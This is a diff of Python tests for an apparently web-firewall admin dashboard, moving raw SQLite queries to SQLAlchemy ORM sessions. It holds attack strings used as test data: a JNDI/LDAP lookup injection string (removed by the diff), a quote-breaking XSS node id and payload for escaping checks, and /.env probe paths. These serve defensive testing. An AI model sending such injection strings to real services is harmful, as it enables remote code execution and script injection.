@@ -6,8 +6,20 @@ import sqlite3
 import tempfile
 import time
 
+from sqlalchemy import func, select
+
 from fairway.app import create_app
 from fairway.config import Config
+from fairway.models import (
+    AccessLog,
+    Alert,
+    Allowlist,
+    Blocklist,
+    Decision,
+    Node,
+    Scenario,
+    URLRule,
+)
 
 
 def _extract_csrf(html_text: str) -> str:
@@ -125,12 +137,11 @@ def test_all_pages_render_zero_cdn_and_csrf_enforced(client, fairway_ctx):
     assert r_ban.status_code == 200
     assert "198.51.100.77" in r_ban.get_data(as_text=True)
 
-    dec_id = (
-        fairway_ctx["db"]
-        .get_fairway_conn()
-        .execute("SELECT id FROM decisions WHERE target = '198.51.100.77'")
-        .fetchone()["id"]
-    )
+    with fairway_ctx["db"].fairway_session() as session:
+        dec_id = session.scalar(
+            select(Decision.id).where(Decision.target == "198.51.100.77")
+        )
+        assert dec_id is not None
     r_del = client.delete(
         f"/decisions/{dec_id}",
         headers={"X-CSRF-Token": csrf_token, "HX-Request": "true"},
@@ -147,19 +158,27 @@ def test_all_pages_render_zero_cdn_and_csrf_enforced(client, fairway_ctx):
     assert r_test.status_code == 200
     body_test = r_test.get_data(as_text=True)
     assert "/.env" in body_test
-    assert "Dotenv / Git Exposure Probe" in body_test
+    assert "rule_env_probe" in body_test
 
     # Alert drawer renders when alert exists
     now = int(time.time())
-    with fairway_ctx["db"].fairway_tx() as conn:
-        conn.execute(
-            """
-            INSERT INTO alerts(ip, country, asn_org, scenario, node_name, host, events_count, sample_urls_json, user_agent, ref_ids_json, created_at)
-            VALUES ('198.51.100.88', 'US', 'AS15169 GOOGLE', 'rule_env_probe', 'edge-1', 'app.example.com', 1, '["/.env"]', 'curl/8', '["fw-1234abcd"]', ?)
-            """,
-            (now,),
+    with fairway_ctx["db"].fairway_tx() as session:
+        alert = Alert(
+            ip="198.51.100.88",
+            country="US",
+            asn_org="AS15169 GOOGLE",
+            scenario="rule_env_probe",
+            node_name="edge-1",
+            host="app.example.com",
+            events_count=1,
+            sample_urls_json='["/.env"]',
+            user_agent="curl/8",
+            ref_ids_json='["fw-1234abcd"]',
+            created_at=now,
         )
-        alert_id = conn.execute("SELECT last_insert_rowid()").fetchone()[0]
+        session.add(alert)
+        session.flush()
+        alert_id = alert.id
     r_drawer = client.get(f"/partials/alerts/{alert_id}")
     assert r_drawer.status_code == 200
     assert "fw-1234abcd" in r_drawer.get_data(as_text=True)
@@ -189,13 +208,25 @@ def test_all_pages_render_zero_cdn_and_csrf_enforced(client, fairway_ctx):
     assert "/.env" in r_v6.get_data(as_text=True)
 
     # Access logs fast-path exact lookup for Ref ID and IP
-    with fairway_ctx["db"].logs_tx() as conn:
-        conn.execute(
-            """
-            INSERT INTO access_logs(ts, node_id, node_name, ip, country, host, method, path, query, status, latency_ms, ua, rule_id, action, ref_id)
-            VALUES (?, 'nd_1', 'edge-1', '198.51.100.9', 'US', 'app.example.com', 'GET', '/.env', '', 403, 1, 'curl', 'rule_env_probe', 'blocked', 'fw-cafe1234')
-            """,
-            (now,),
+    with fairway_ctx["db"].logs_tx() as session:
+        session.add(
+            AccessLog(
+                ts=now,
+                node_id="nd_1",
+                node_name="edge-1",
+                ip="198.51.100.9",
+                country="US",
+                host="app.example.com",
+                method="GET",
+                path="/.env",
+                query="",
+                status=403,
+                latency_ms=1,
+                ua="curl",
+                rule_id="rule_env_probe",
+                action="blocked",
+                ref_id="fw-cafe1234",
+            )
         )
     r_ref = client.get("/partials/logs/table?q=fw-cafe1234")
     assert r_ref.status_code == 200
@@ -207,15 +238,34 @@ def test_all_pages_render_zero_cdn_and_csrf_enforced(client, fairway_ctx):
 
     # Nodes table surfaces Synced / Lagging ETag status and dropped events badge
     fleet_etag = fairway_ctx["cache"].get_etag()
-    with fairway_ctx["db"].fairway_tx() as conn:
-        conn.execute(
-            """
-            INSERT INTO nodes(id, name, api_key_hash, status, last_seen, total_blocked, total_requests, total_dropped, synced_etag, created_at)
-            VALUES
-              ('nd_sync', 'edge-synced', 'h_sync', 'active', ?, 5, 100, 0, ?, ?),
-              ('nd_lag', 'edge-lagging', 'h_lag', 'active', ?, 2, 50, 19, 'v0-oldetag', ?)
-            """,
-            (now, fleet_etag, now, now, now),
+    with fairway_ctx["db"].fairway_tx() as session:
+        session.add_all(
+            [
+                Node(
+                    id="nd_sync",
+                    name="edge-synced",
+                    api_key_hash="h_sync",
+                    status="active",
+                    last_seen=now,
+                    total_blocked=5,
+                    total_requests=100,
+                    total_dropped=0,
+                    synced_etag=fleet_etag,
+                    created_at=now,
+                ),
+                Node(
+                    id="nd_lag",
+                    name="edge-lagging",
+                    api_key_hash="h_lag",
+                    status="active",
+                    last_seen=now,
+                    total_blocked=2,
+                    total_requests=50,
+                    total_dropped=19,
+                    synced_etag="v0-oldetag",
+                    created_at=now,
+                ),
+            ]
         )
     r_nodes = client.get("/partials/nodes/table")
     assert r_nodes.status_code == 200
@@ -252,18 +302,16 @@ def test_rules_and_scenarios_full_crud_presets_and_tester(client, fairway_ctx):
     assert r_create.status_code == 200
     assert "Custom Referer Trap" in r_create.get_data(as_text=True)
 
-    row = (
-        fairway_ctx["db"]
-        .get_fairway_conn()
-        .execute("SELECT * FROM url_rules WHERE name = 'Custom Referer Trap'")
-        .fetchone()
-    )
-    assert row is not None
-    assert row["target"] == "header"
-    assert row["header_name"] == "Referer"
-    assert row["count_threshold"] == 5
-    assert row["count_window_sec"] == 120
-    rule_id = row["id"]
+    with fairway_ctx["db"].fairway_session() as session:
+        row = session.scalar(
+            select(URLRule).where(URLRule.name == "Custom Referer Trap")
+        )
+        assert row is not None
+        assert row.target == "header"
+        assert row.header_name == "Referer"
+        assert row.count_threshold == 5
+        assert row.count_window_sec == 120
+        rule_id = row.id
 
     # 2. Load Edit modal & submit full edit
     r_edit_modal = client.get(f"/partials/rules/url/{rule_id}/edit")
@@ -278,7 +326,7 @@ def test_rules_and_scenarios_full_crud_presets_and_tester(client, fairway_ctx):
             "target": "header",
             "header_name": "Referer",
             "match_type": "contains_ci",
-            "patterns": "${jndi:",
+            "patterns": "custom-evil-ref.invalid",
             "methods": "POST",
             "include_hosts": "*.example.com",
             "exclude_hosts": "",
@@ -304,7 +352,7 @@ def test_rules_and_scenarios_full_crud_presets_and_tester(client, fairway_ctx):
             "url": "/",
             "ua": "Mozilla/5.0",
             "header_name": "Referer",
-            "header_value": "${jndi:ldap://evil/x}",
+            "header_value": "https://custom-evil-ref.invalid/x",
         },
         headers=hdrs,
     )
@@ -319,7 +367,7 @@ def test_rules_and_scenarios_full_crud_presets_and_tester(client, fairway_ctx):
             "url": "/",
             "ua": "Mozilla/5.0",
             "header_name": "Referer",
-            "header_value": "${jndi:ldap://evil/x}",
+            "header_value": "https://custom-evil-ref.invalid/x",
         },
         headers=hdrs,
     )
@@ -348,12 +396,11 @@ def test_rules_and_scenarios_full_crud_presets_and_tester(client, fairway_ctx):
     )
     assert r_sc.status_code == 200
     assert "Portal Auth Strict" in r_sc.get_data(as_text=True)
-    sc_id = (
-        fairway_ctx["db"]
-        .get_fairway_conn()
-        .execute("SELECT id FROM scenarios WHERE name = 'Portal Auth Strict'")
-        .fetchone()["id"]
-    )
+    with fairway_ctx["db"].fairway_session() as session:
+        sc_id = session.scalar(
+            select(Scenario.id).where(Scenario.name == "Portal Auth Strict")
+        )
+        assert sc_id is not None
     assert client.get(f"/partials/rules/scenarios/{sc_id}/edit").status_code == 200
     r_sc_tog = client.post(
         f"/rules/scenarios/{sc_id}", data={"toggle": "distinct_paths"}, headers=hdrs
@@ -417,12 +464,11 @@ ban_duration_sec: 3600
     assert r_add_yaml.status_code == 200
     assert "YAML Authored Trap" in r_add_yaml.get_data(as_text=True)
 
-    rule_id = (
-        fairway_ctx["db"]
-        .get_fairway_conn()
-        .execute("SELECT id FROM url_rules WHERE name = 'YAML Authored Trap'")
-        .fetchone()["id"]
-    )
+    with fairway_ctx["db"].fairway_session() as session:
+        rule_id = session.scalar(
+            select(URLRule.id).where(URLRule.name == "YAML Authored Trap")
+        )
+        assert rule_id is not None
     r_modal_yaml = client.get(f"/partials/rules/url/{rule_id}/edit?mode=yaml")
     assert r_modal_yaml.status_code == 200
     modal_html = r_modal_yaml.get_data(as_text=True)
@@ -447,14 +493,11 @@ ban_duration_sec: 7200
         headers=hdrs,
     )
     assert r_edit_yaml.status_code == 200
-    row = (
-        fairway_ctx["db"]
-        .get_fairway_conn()
-        .execute("SELECT name, ban_duration_sec FROM url_rules WHERE id = ?", (rule_id,))
-        .fetchone()
-    )
-    assert row["name"] == "YAML Authored Trap Updated"
-    assert row["ban_duration_sec"] == 7200
+    with fairway_ctx["db"].fairway_session() as session:
+        row = session.get(URLRule, rule_id)
+        assert row is not None
+        assert row.name == "YAML Authored Trap Updated"
+        assert row.ban_duration_sec == 7200
 
     # Invalid RE2 regex in single-rule YAML editor returns 400 + inline error retarget
     r_bad_re = client.post(
@@ -491,12 +534,11 @@ ban_duration_sec: 3600
         headers=hdrs,
     )
     assert r_sc_yaml.status_code == 200
-    sc_id = (
-        fairway_ctx["db"]
-        .get_fairway_conn()
-        .execute("SELECT id FROM scenarios WHERE name = 'YAML Scoped Scenario'")
-        .fetchone()["id"]
-    )
+    with fairway_ctx["db"].fairway_session() as session:
+        sc_id = session.scalar(
+            select(Scenario.id).where(Scenario.name == "YAML Scoped Scenario")
+        )
+        assert sc_id is not None
     r_sc_edit = client.post(
         f"/rules/scenarios/{sc_id}/edit-yaml",
         data={
@@ -510,17 +552,13 @@ window_sec: 60
         headers=hdrs,
     )
     assert r_sc_edit.status_code == 200
-    assert (
-        fairway_ctx["db"]
-        .get_fairway_conn()
-        .execute("SELECT threshold FROM scenarios WHERE id = ?", (sc_id,))
-        .fetchone()["threshold"]
-        == 8
-    )
+    with fairway_ctx["db"].fairway_session() as session:
+        assert session.scalar(select(Scenario.threshold).where(Scenario.id == sc_id)) == 8
 
     # 4. Full YAML Editor Validate & Apply (scope='rules' preserves blocklists & allowlists!)
-    bl_before = fairway_ctx["db"].get_fairway_conn().execute("SELECT COUNT(*) FROM blocklists").fetchone()[0]
-    al_before = fairway_ctx["db"].get_fairway_conn().execute("SELECT COUNT(*) FROM allowlists").fetchone()[0]
+    with fairway_ctx["db"].fairway_session() as session:
+        bl_before = int(session.scalar(select(func.count()).select_from(Blocklist)) or 0)
+        al_before = int(session.scalar(select(func.count()).select_from(Allowlist)) or 0)
     rules_only_doc = """
 version: 1
 url_rules:
@@ -553,10 +591,11 @@ scenarios:
     assert r_apply.status_code == 200
     assert "YAML applied" in r_apply.get_data(as_text=True)
     # Blocklists & allowlists MUST remain untouched when scope='rules'
-    assert fairway_ctx["db"].get_fairway_conn().execute("SELECT COUNT(*) FROM blocklists").fetchone()[0] == bl_before
-    assert fairway_ctx["db"].get_fairway_conn().execute("SELECT COUNT(*) FROM allowlists").fetchone()[0] == al_before
-    assert fairway_ctx["db"].get_fairway_conn().execute("SELECT COUNT(*) FROM url_rules").fetchone()[0] == 1
-    assert fairway_ctx["db"].get_fairway_conn().execute("SELECT COUNT(*) FROM scenarios").fetchone()[0] == 1
+    with fairway_ctx["db"].fairway_session() as session:
+        assert int(session.scalar(select(func.count()).select_from(Blocklist)) or 0) == bl_before
+        assert int(session.scalar(select(func.count()).select_from(Allowlist)) or 0) == al_before
+        assert int(session.scalar(select(func.count()).select_from(URLRule)) or 0) == 1
+        assert int(session.scalar(select(func.count()).select_from(Scenario)) or 0) == 1
 
 
 def test_blocklists_management_full_flow(client, fairway_ctx, monkeypatch):
@@ -566,10 +605,14 @@ def test_blocklists_management_full_flow(client, fairway_ctx, monkeypatch):
 
     # 1. Custom trusted_proxy must NOT inflate Cloudflare range count
     now = int(time.time())
-    with db.fairway_tx() as conn:
-        conn.execute(
-            "INSERT INTO allowlists(cidr, kind, note, created_at) VALUES ('198.51.100.0/24', 'trusted_proxy', 'Custom LB', ?)",
-            (now,),
+    with db.fairway_tx() as session:
+        session.add(
+            Allowlist(
+                cidr="198.51.100.0/24",
+                kind="trusted_proxy",
+                note="Custom LB",
+                created_at=now,
+            )
         )
     r_bl = client.get("/blocklists")
     assert r_bl.status_code == 200
@@ -609,11 +652,12 @@ def test_blocklists_management_full_flow(client, fairway_ctx, monkeypatch):
     )
     assert r_dup.status_code == 400
 
-    feed_row = db.get_fairway_conn().execute(
-        "SELECT id, entry_count FROM blocklists WHERE name = 'Lab Custom Feed'"
-    ).fetchone()
-    assert feed_row is not None and feed_row["entry_count"] == 2
-    feed_id = feed_row["id"]
+    with db.fairway_session() as session:
+        feed_row = session.scalar(
+            select(Blocklist).where(Blocklist.name == "Lab Custom Feed")
+        )
+        assert feed_row is not None and feed_row.entry_count == 2
+        feed_id = feed_row.id
 
     # 3. Edit modal renders and updates feed cleanly
     r_edit_modal = client.get(f"/partials/blocklists/{feed_id}/edit")
@@ -678,7 +722,8 @@ def test_blocklists_management_full_flow(client, fairway_ctx, monkeypatch):
     assert "FireHOL Level 2" in r_inst.get_data(as_text=True)
 
     # 8. Blocklists YAML tab validate & apply (preserves url_rules & scenarios)
-    rules_before = db.get_fairway_conn().execute("SELECT COUNT(*) FROM url_rules").fetchone()[0]
+    with db.fairway_session() as session:
+        rules_before = int(session.scalar(select(func.count()).select_from(URLRule)) or 0)
     r_yaml_tab = client.get("/blocklists?tab=yaml")
     assert r_yaml_tab.status_code == 200
     assert "Blocklists YAML Configuration" in r_yaml_tab.get_data(as_text=True)
@@ -708,13 +753,20 @@ blocklists:
         headers=hdrs,
     )
     assert r_bl_apply.status_code == 200
-    assert db.get_fairway_conn().execute("SELECT COUNT(*) FROM blocklists").fetchone()[0] == 1
-    assert db.get_fairway_conn().execute("SELECT COUNT(*) FROM url_rules").fetchone()[0] == rules_before
+    with db.fairway_session() as session:
+        assert int(session.scalar(select(func.count()).select_from(Blocklist)) or 0) == 1
+        assert int(session.scalar(select(func.count()).select_from(URLRule)) or 0) == rules_before
 
     # 9. Sync All Enabled button
     r_sync_all = client.post("/blocklists/sync-all", headers=hdrs)
     assert r_sync_all.status_code == 200
-    assert db.get_fairway_conn().execute("SELECT entry_count FROM blocklists WHERE id = 'only_feed_1'").fetchone()[0] == 2
+    with db.fairway_session() as session:
+        assert (
+            session.scalar(
+                select(Blocklist.entry_count).where(Blocklist.id == "only_feed_1")
+            )
+            == 2
+        )
 
 
 def test_security_engines_filters_drawer_actions_and_enrollment(client, fairway_ctx):
@@ -730,34 +782,102 @@ def test_security_engines_filters_drawer_actions_and_enrollment(client, fairway_
     assert fleet_etag
 
     now = int(time.time())
-    with db.fairway_tx() as conn:
-        conn.execute(
-            """
-            INSERT INTO nodes(id, name, api_key_hash, status, caddy_version, plugin_version, last_seen, total_blocked, total_requests, total_dropped, synced_etag, created_at)
-            VALUES
-              ('nd_on', 'edge-eu-01', 'hash_on', 'active', '2.9.0', '0.1.0', ?, 25, 1000, 3, ?, ?),
-              ('nd_pend', 'edge-us-02', 'hash_pend', 'pending', '2.9.0', '0.1.0', ?, 0, 0, 0, '', ?),
-              ('nd_rev', 'edge-ap-03', 'hash_rev', 'revoked', '2.9.0', '0.1.0', ?, 5, 50, 0, 'v0-old', ?)
-            """,
-            (now, fleet_etag, now - 3600, now, now - 60, now - 500, now - 7200),
-        )
-        conn.execute(
-            """
-            INSERT INTO alerts(ip, country, scenario, node_name, host, events_count, created_at)
-            VALUES ('203.0.113.55', 'US', 'rule_env_probe', 'edge-eu-01', 'app.example.com', 1, ?)
-            """,
-            (now - 30,),
-        )
-    with db.logs_tx() as conn:
-        conn.executemany(
-            """
-            INSERT INTO access_logs(ts, node_id, node_name, ip, country, host, method, path, query, status, latency_ms, ua, rule_id, action, ref_id)
-            VALUES (?, 'nd_on', 'edge-eu-01', '203.0.113.55', 'US', ?, 'GET', '/', '', ?, 2, 'ua', '', ?, '')
-            """,
+    with db.fairway_tx() as session:
+        session.add_all(
             [
-                (now - 40, "app.example.com", 403, "blocked"),
-                (now - 20, "app.example.com", 200, "allow"),
-            ],
+                Node(
+                    id="nd_on",
+                    name="edge-eu-01",
+                    api_key_hash="hash_on",
+                    status="active",
+                    caddy_version="2.9.0",
+                    plugin_version="0.1.0",
+                    last_seen=now,
+                    total_blocked=25,
+                    total_requests=1000,
+                    total_dropped=3,
+                    synced_etag=fleet_etag,
+                    created_at=now - 3600,
+                ),
+                Node(
+                    id="nd_pend",
+                    name="edge-us-02",
+                    api_key_hash="hash_pend",
+                    status="pending",
+                    caddy_version="2.9.0",
+                    plugin_version="0.1.0",
+                    last_seen=now,
+                    total_blocked=0,
+                    total_requests=0,
+                    total_dropped=0,
+                    synced_etag="",
+                    created_at=now - 60,
+                ),
+                Node(
+                    id="nd_rev",
+                    name="edge-ap-03",
+                    api_key_hash="hash_rev",
+                    status="revoked",
+                    caddy_version="2.9.0",
+                    plugin_version="0.1.0",
+                    last_seen=now - 500,
+                    total_blocked=5,
+                    total_requests=50,
+                    total_dropped=0,
+                    synced_etag="v0-old",
+                    created_at=now - 7200,
+                ),
+            ]
+        )
+        session.add(
+            Alert(
+                ip="203.0.113.55",
+                country="US",
+                scenario="rule_env_probe",
+                node_name="edge-eu-01",
+                host="app.example.com",
+                events_count=1,
+                created_at=now - 30,
+            )
+        )
+    with db.logs_tx() as session:
+        session.add_all(
+            [
+                AccessLog(
+                    ts=now - 40,
+                    node_id="nd_on",
+                    node_name="edge-eu-01",
+                    ip="203.0.113.55",
+                    country="US",
+                    host="app.example.com",
+                    method="GET",
+                    path="/",
+                    query="",
+                    status=403,
+                    latency_ms=2,
+                    ua="ua",
+                    rule_id="",
+                    action="blocked",
+                    ref_id="",
+                ),
+                AccessLog(
+                    ts=now - 20,
+                    node_id="nd_on",
+                    node_name="edge-eu-01",
+                    ip="203.0.113.55",
+                    country="US",
+                    host="app.example.com",
+                    method="GET",
+                    path="/",
+                    query="",
+                    status=200,
+                    latency_ms=2,
+                    ua="ua",
+                    rule_id="",
+                    action="allow",
+                    ref_id="",
+                ),
+            ]
         )
 
     # 1. Main /nodes page shows convergence, pending banner, block rate, alerts badge, Re-activate label
@@ -794,23 +914,25 @@ def test_security_engines_filters_drawer_actions_and_enrollment(client, fairway_
     # 4. Approve All Pending approves pending nodes without touching revoked nodes
     r_app_all = client.post("/nodes/approve-all", headers=hdrs)
     assert r_app_all.status_code == 200
-    assert db.get_fairway_conn().execute("SELECT status FROM nodes WHERE id = 'nd_pend'").fetchone()[0] == "active"
-    assert db.get_fairway_conn().execute("SELECT status FROM nodes WHERE id = 'nd_rev'").fetchone()[0] == "revoked"
+    with db.fairway_session() as session:
+        assert session.scalar(select(Node.status).where(Node.id == "nd_pend")) == "active"
+        assert session.scalar(select(Node.status).where(Node.id == "nd_rev")) == "revoked"
 
-    # 5. Reset counters zeroes SQLite + RAM heartbeat overlay
+    # 5. Reset counters zeroes DB + RAM heartbeat overlay
     heartbeats.record("nd_on", 10, 100, dropped_delta=2)
     r_reset = client.post("/nodes/nd_on/reset-counters", headers=hdrs)
     assert r_reset.status_code == 200
-    row_on = db.get_fairway_conn().execute(
-        "SELECT total_blocked, total_requests, total_dropped FROM nodes WHERE id = 'nd_on'"
-    ).fetchone()
-    assert (row_on["total_blocked"], row_on["total_requests"], row_on["total_dropped"]) == (0, 0, 0)
+    with db.fairway_session() as session:
+        row_on = session.get(Node, "nd_on")
+        assert row_on is not None
+        assert (row_on.total_blocked, row_on.total_requests, row_on.total_dropped) == (0, 0, 0)
     assert heartbeats.get_overlay()["nd_on"]["blocked"] == 0
 
     # 6. Rotate Key invalidates api_key_hash so node re-enrolls on next 401
     r_rot = client.post("/nodes/nd_on/rotate-key", headers=hdrs)
     assert r_rot.status_code == 200
-    new_hash = db.get_fairway_conn().execute("SELECT api_key_hash FROM nodes WHERE id = 'nd_on'").fetchone()[0]
+    with db.fairway_session() as session:
+        new_hash = session.scalar(select(Node.api_key_hash).where(Node.id == "nd_on"))
     assert new_hash != "hash_on" and new_hash.startswith("rot_")
 
     # 7. Delete node clears RAM heartbeat overlay too
@@ -835,9 +957,10 @@ def test_yaml_unchecked_replace_preserves_existing_rules_and_blocklists(client, 
     csrf_token = _extract_csrf(client.get("/rules").get_data(as_text=True))
     hdrs = {"X-CSRF-Token": csrf_token, "HX-Request": "true"}
 
-    rules_before = db.get_fairway_conn().execute("SELECT COUNT(*) FROM url_rules").fetchone()[0]
-    scenarios_before = db.get_fairway_conn().execute("SELECT COUNT(*) FROM scenarios").fetchone()[0]
-    bl_before = db.get_fairway_conn().execute("SELECT COUNT(*) FROM blocklists").fetchone()[0]
+    with db.fairway_session() as session:
+        rules_before = int(session.scalar(select(func.count()).select_from(URLRule)) or 0)
+        scenarios_before = int(session.scalar(select(func.count()).select_from(Scenario)) or 0)
+        bl_before = int(session.scalar(select(func.count()).select_from(Blocklist)) or 0)
     assert rules_before >= 1
     assert bl_before >= 1
 
@@ -867,8 +990,9 @@ scenarios: []
         headers=hdrs,
     )
     assert r_apply.status_code == 200
-    assert db.get_fairway_conn().execute("SELECT COUNT(*) FROM url_rules").fetchone()[0] == rules_before + 1
-    assert db.get_fairway_conn().execute("SELECT COUNT(*) FROM scenarios").fetchone()[0] == scenarios_before
+    with db.fairway_session() as session:
+        assert int(session.scalar(select(func.count()).select_from(URLRule)) or 0) == rules_before + 1
+        assert int(session.scalar(select(func.count()).select_from(Scenario)) or 0) == scenarios_before
 
     # Same for blocklists YAML editor: omitting `replace` preserves existing feeds
     new_bl_doc = """
@@ -895,7 +1019,8 @@ blocklists:
         headers=hdrs,
     )
     assert r_bl_apply.status_code == 200
-    assert db.get_fairway_conn().execute("SELECT COUNT(*) FROM blocklists").fetchone()[0] == bl_before + 1
+    with db.fairway_session() as session:
+        assert int(session.scalar(select(func.count()).select_from(Blocklist)) or 0) == bl_before + 1
 
 
 def test_malformed_ints_broad_prefix_and_filter_preservation(client, fairway_ctx):
@@ -927,10 +1052,8 @@ def test_malformed_ints_broad_prefix_and_filter_preservation(client, fairway_ctx
         )
         assert r_broad.status_code == 400, f"Expected 400 for {bad_cidr}, got {r_broad.status_code}"
         assert "too broad" in r_broad.headers.get("HX-Trigger", "")
-        row = db.get_fairway_conn().execute(
-            "SELECT 1 FROM decisions WHERE target = ?", (bad_cidr,)
-        ).fetchone()
-        assert row is None
+        with db.fairway_session() as session:
+            assert session.scalar(select(Decision.id).where(Decision.target == bad_cidr)) is None
 
     # Valid /8 IPv4 and /24 IPv6 are allowed
     r_v4_ok = client.post(
@@ -941,7 +1064,9 @@ def test_malformed_ints_broad_prefix_and_filter_preservation(client, fairway_ctx
     assert r_v4_ok.status_code == 200
 
     # Malformed inline scenario update fields must not 500
-    sc_id = db.get_fairway_conn().execute("SELECT id FROM scenarios LIMIT 1").fetchone()["id"]
+    with db.fairway_session() as session:
+        sc_id = session.scalar(select(Scenario.id).limit(1))
+        rule_id = session.scalar(select(URLRule.id).where(URLRule.id == "rule_env_probe"))
     r_sc_bad = client.post(
         f"/rules/scenarios/{sc_id}",
         data={"threshold": "oops", "window_sec": "nope", "ban_duration_sec": "NaN"},
@@ -950,9 +1075,6 @@ def test_malformed_ints_broad_prefix_and_filter_preservation(client, fairway_ctx
     assert r_sc_bad.status_code == 200
 
     # Rule toggle preserves active search/category/status filters submitted via hx-include
-    rule_id = db.get_fairway_conn().execute(
-        "SELECT id FROM url_rules WHERE id = 'rule_env_probe'"
-    ).fetchone()["id"]
     r_tog = client.post(
         f"/rules/url/{rule_id}/update",
         data={"toggle": "dry_run", "q": "env", "status": "all"},
@@ -971,29 +1093,52 @@ def test_xss_data_copy_and_ui_template_fixes(client, fairway_ctx):
     node_xss_id = "nd_');alert(1);"
 
     # Insert alert, access log, and node with quote-breaking payloads
-    with db.fairway_tx() as conn:
-        conn.execute(
-            """
-            INSERT INTO alerts(ip, country, asn_org, scenario, node_name, host, events_count, sample_urls_json, user_agent, ref_ids_json, created_at)
-            VALUES (?, 'US', 'AS1', 'rule_env_probe', 'edge-xss', 'app.example.com', 1, '["/.env"]', 'ua', ?, ?)
-            """,
-            (xss_payload, f'["{xss_payload}"]', now),
+    with db.fairway_tx() as session:
+        alert = Alert(
+            ip=xss_payload,
+            country="US",
+            asn_org="AS1",
+            scenario="rule_env_probe",
+            node_name="edge-xss",
+            host="app.example.com",
+            events_count=1,
+            sample_urls_json='["/.env"]',
+            user_agent="ua",
+            ref_ids_json=f'["{xss_payload}"]',
+            created_at=now,
         )
-        alert_id = conn.execute("SELECT last_insert_rowid()").fetchone()[0]
-        conn.execute(
-            """
-            INSERT INTO nodes(id, name, api_key_hash, status, last_seen, created_at)
-            VALUES (?, 'edge-xss', 'h_xss', 'active', ?, ?)
-            """,
-            (node_xss_id, now, now),
+        session.add(alert)
+        session.flush()
+        alert_id = alert.id
+        session.add(
+            Node(
+                id=node_xss_id,
+                name="edge-xss",
+                api_key_hash="h_xss",
+                status="active",
+                last_seen=now,
+                created_at=now,
+            )
         )
-    with db.logs_tx() as conn:
-        conn.execute(
-            """
-            INSERT INTO access_logs(ts, node_id, node_name, ip, country, host, method, path, query, status, latency_ms, ua, rule_id, action, ref_id)
-            VALUES (?, 'nd_1', 'edge-xss', '198.51.100.1', 'US', 'app.example.com', 'GET', '/', '', 403, 1, 'ua', '', 'blocked', ?)
-            """,
-            (now, xss_payload),
+    with db.logs_tx() as session:
+        session.add(
+            AccessLog(
+                ts=now,
+                node_id="nd_1",
+                node_name="edge-xss",
+                ip="198.51.100.1",
+                country="US",
+                host="app.example.com",
+                method="GET",
+                path="/",
+                query="",
+                status=403,
+                latency_ms=1,
+                ua="ua",
+                rule_id="",
+                action="blocked",
+                ref_id=xss_payload,
+            )
         )
 
     for url, expected_attr in (
@@ -1049,9 +1194,11 @@ def test_blocklist_auth_header_masking_and_concurrent_sync_all(client, fairway_c
         headers=hdrs,
     )
     assert r_add.status_code == 200
-    feed_id = db.get_fairway_conn().execute(
-        "SELECT id FROM blocklists WHERE name = 'Auth Protected Feed'"
-    ).fetchone()["id"]
+    with db.fairway_session() as session:
+        feed_id = session.scalar(
+            select(Blocklist.id).where(Blocklist.name == "Auth Protected Feed")
+        )
+        assert feed_id is not None
 
     # Edit modal MUST NOT render plaintext auth_header in form input OR YAML textarea
     r_modal = client.get(f"/partials/blocklists/{feed_id}/edit")
@@ -1077,9 +1224,10 @@ def test_blocklist_auth_header_masking_and_concurrent_sync_all(client, fairway_c
         headers=hdrs,
     )
     assert r_edit_keep.status_code == 200
-    saved = db.get_fairway_conn().execute(
-        "SELECT auth_header FROM blocklists WHERE id = ?", (feed_id,)
-    ).fetchone()["auth_header"]
+    with db.fairway_session() as session:
+        saved = session.scalar(
+            select(Blocklist.auth_header).where(Blocklist.id == feed_id)
+        )
     assert saved == secret_hdr
 
     # Editing with clear_auth_header=1 clears saved secret
@@ -1098,9 +1246,10 @@ def test_blocklist_auth_header_masking_and_concurrent_sync_all(client, fairway_c
         headers=hdrs,
     )
     assert r_edit_clear.status_code == 200
-    cleared = db.get_fairway_conn().execute(
-        "SELECT auth_header FROM blocklists WHERE id = ?", (feed_id,)
-    ).fetchone()["auth_header"]
+    with db.fairway_session() as session:
+        cleared = session.scalar(
+            select(Blocklist.auth_header).where(Blocklist.id == feed_id)
+        )
     assert cleared == ""
 
     # Concurrent sync-all executes cleanly across multiple enabled feeds
@@ -1129,9 +1278,11 @@ def test_settings_routes_and_db_backup_scrubs_secret_key(client, fairway_ctx):
     )
     assert r_add_al.status_code == 200
     assert "198.51.100.10/32" in r_add_al.get_data(as_text=True)
-    al_id = db.get_fairway_conn().execute(
-        "SELECT id FROM allowlists WHERE cidr = '198.51.100.10/32'"
-    ).fetchone()["id"]
+    with db.fairway_session() as session:
+        al_id = session.scalar(
+            select(Allowlist.id).where(Allowlist.cidr == "198.51.100.10/32")
+        )
+        assert al_id is not None
     r_del_al = client.delete(f"/settings/allowlists/{al_id}", headers=hdrs)
     assert r_del_al.status_code == 200
     assert "198.51.100.10/32" not in r_del_al.get_data(as_text=True)
@@ -1156,13 +1307,25 @@ def test_settings_routes_and_db_backup_scrubs_secret_key(client, fairway_ctx):
 
     # 3. Retention save & prune (including malformed log_retention_days -> no 500)
     old_ts = int(time.time()) - 20 * 86400
-    with db.logs_tx() as conn:
-        conn.execute(
-            """
-            INSERT INTO access_logs(ts, node_id, node_name, ip, country, host, method, path, query, status, latency_ms, ua, rule_id, action, ref_id)
-            VALUES (?, 'nd_1', 'edge-1', '198.51.100.5', 'US', 'app.example.com', 'GET', '/old', '', 200, 1, 'ua', '', 'allow', '')
-            """,
-            (old_ts,),
+    with db.logs_tx() as session:
+        session.add(
+            AccessLog(
+                ts=old_ts,
+                node_id="nd_1",
+                node_name="edge-1",
+                ip="198.51.100.5",
+                country="US",
+                host="app.example.com",
+                method="GET",
+                path="/old",
+                query="",
+                status=200,
+                latency_ms=1,
+                ua="ua",
+                rule_id="",
+                action="allow",
+                ref_id="",
+            )
         )
     r_ret_bad = client.post(
         "/settings/retention",
@@ -1179,7 +1342,18 @@ def test_settings_routes_and_db_backup_scrubs_secret_key(client, fairway_ctx):
     )
     assert r_prune.status_code == 302
     assert db.get_setting("log_retention_days") == "5"
-    assert db.get_logs_conn().execute("SELECT COUNT(*) FROM access_logs WHERE path = '/old'").fetchone()[0] == 0
+    with db.logs_session() as session:
+        assert (
+            int(
+                session.scalar(
+                    select(func.count())
+                    .select_from(AccessLog)
+                    .where(AccessLog.path == "/old")
+                )
+                or 0
+            )
+            == 0
+        )
 
     # 4. Notifications save (including malformed smtp_port -> clean fallback)
     r_notif = client.post(
@@ -1200,28 +1374,35 @@ def test_settings_routes_and_db_backup_scrubs_secret_key(client, fairway_ctx):
     assert db.get_setting("smtp_port") == "587"
